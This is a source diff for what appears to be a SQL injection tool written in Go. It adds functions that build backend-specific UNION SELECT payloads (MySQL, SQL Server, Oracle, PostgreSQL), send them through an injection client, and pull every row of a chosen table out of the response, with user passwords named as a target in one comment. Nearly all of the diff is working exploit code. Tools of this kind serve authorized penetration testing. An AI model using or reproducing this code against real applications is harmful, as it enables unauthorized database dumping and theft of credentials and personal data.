@@ -19,7 +19,9 @@ package union
 import (
 	"context"
 	"fmt"
+	"html"
 	"math/rand"
+	"regexp"
 	"strings"
 
 	"github.com/SobhanYasami/sqlex/internal/config"
@@ -413,6 +415,140 @@ func DetectTextColumn(
 		case parsed:
 			res.ParsedOnly = append(res.ParsedOnly, pos)
 		}
+	}
+	return res, nil
+}
+
+// -- Reading rows through the UNION --------------------------------------
+
+// DumpResult is the outcome of a UNION-based row read.
+type DumpResult struct {
+	Columns []string
+	Rows    [][]string
+	Payload string
+	// Truncated reports that the marker was found but at least one row could
+	// not be split into the expected number of fields, which usually means a
+	// value contained the separator or the page cut the row short.
+	Truncated int
+}
+
+// concatExpr renders "col1 || sep || col2 || ..." for the backend, with every
+// column cast to text and NULL-coalesced.
+//
+// Both parts matter. Without the cast, a non-text column is a type error on
+// PostgreSQL and Oracle the moment it meets a string; without the coalesce, a
+// single NULL field silently annihilates the whole concatenation on every back
+// end except MySQL's CONCAT_WS -- so one empty password would drop that user's
+// row entirely rather than showing an empty field.
+func concatExpr(backend string, cols []string, sep string) string {
+	lit := quoteLiteral(sep)
+	parts := make([]string, 0, len(cols)*2-1)
+	for i, c := range cols {
+		if i > 0 {
+			parts = append(parts, lit)
+		}
+		parts = append(parts, textCast(backend, c))
+	}
+	switch backend {
+	case "MySQL":
+		return "CONCAT(" + strings.Join(parts, ",") + ")"
+	case "Microsoft SQL Server":
+		return strings.Join(parts, "+")
+	default: // PostgreSQL, Oracle, SQLite and anything else ANSI-ish
+		return strings.Join(parts, "||")
+	}
+}
+
+// textCast wraps one column so it is a non-NULL string.
+func textCast(backend, col string) string {
+	switch backend {
+	case "MySQL":
+		return "IFNULL(CAST(" + col + " AS CHAR),'')"
+	case "Microsoft SQL Server":
+		return "ISNULL(CAST(" + col + " AS NVARCHAR(4000)),'')"
+	case "Oracle":
+		return "NVL(CAST(" + col + " AS VARCHAR2(4000)),'')"
+	default:
+		return "COALESCE(CAST(" + col + " AS TEXT),'')"
+	}
+}
+
+// DumpPayload renders the full UNION that reads table.cols through the given
+// text column, fencing each row between markers.
+func DumpPayload(prefix, suffix, backend, table string, cols []string, position, width int, marker, sep string) string {
+	fenced := concatExpr(backend, cols, sep)
+	lit := quoteLiteral(marker)
+	switch backend {
+	case "MySQL":
+		fenced = "CONCAT(" + lit + "," + fenced + "," + lit + ")"
+	case "Microsoft SQL Server":
+		fenced = lit + "+" + fenced + "+" + lit
+	default:
+		fenced = lit + "||" + fenced + "||" + lit
+	}
+	parts := make([]string, width)
+	for i := range parts {
+		parts[i] = "NULL"
+	}
+	if position >= 1 && position <= width {
+		parts[position-1] = fenced
+	}
+	return breakOut(prefix) + "UNION SELECT " + strings.Join(parts, ",") +
+		" FROM " + table + suffix
+}
+
+// DumpTable reads every row of table.cols out in a single request.
+//
+// The values are fenced between a random marker rather than parsed out of the
+// page structure. An application renders a UNION row through whatever template
+// it uses for real rows -- tags, escaping and truncation included -- so keying
+// on the marker is the only extraction that does not have to model the page.
+func DumpTable(
+	ctx context.Context,
+	cfg *config.Config,
+	rs *config.RunState,
+	client *request.Client,
+	uctx Ctx,
+	table string,
+	cols []string,
+	position, width int,
+) (*DumpResult, error) {
+	if len(cols) == 0 {
+		return nil, fmt.Errorf("no columns named; pass -C")
+	}
+	if position < 1 || position > width {
+		return nil, fmt.Errorf("column %d is not a usable text column in a %d-column query", position, width)
+	}
+	marker := randomProbeValue()
+	sep := randomProbeValue()
+	payload := DumpPayload(uctx.Prefix, uctx.Suffix, uctx.Backend, table, cols, position, width, marker, sep)
+
+	resp, err := inject.Expression(ctx, cfg, rs, client, uctx.Inject, payload, false)
+	if err != nil {
+		return nil, fmt.Errorf("union dump: %w", err)
+	}
+	if ok, note := acceptor(uctx)(resp, payload); !ok {
+		return nil, fmt.Errorf("union dump rejected (%s); check the table and column names", note)
+	}
+	res := &DumpResult{Columns: cols, Payload: payload}
+
+	// The payload echo carries the marker and the separator, so it has to go
+	// before the body is scanned or the first "row" found is the request.
+	body := utils.StripPayloadEcho(resp.Text, payload)
+	re, err := regexp.Compile(regexp.QuoteMeta(marker) + `(.*?)` + regexp.QuoteMeta(marker))
+	if err != nil {
+		return nil, err
+	}
+	for _, m := range re.FindAllStringSubmatch(body, -1) {
+		fields := strings.Split(html.UnescapeString(m[1]), sep)
+		if len(fields) != len(cols) {
+			res.Truncated++
+			continue
+		}
+		res.Rows = append(res.Rows, fields)
+	}
+	if len(res.Rows) == 0 && res.Truncated == 0 {
+		return res, fmt.Errorf("the query ran but no fenced row came back; column %d may not be rendered", position)
 	}
 	return res, nil
 }
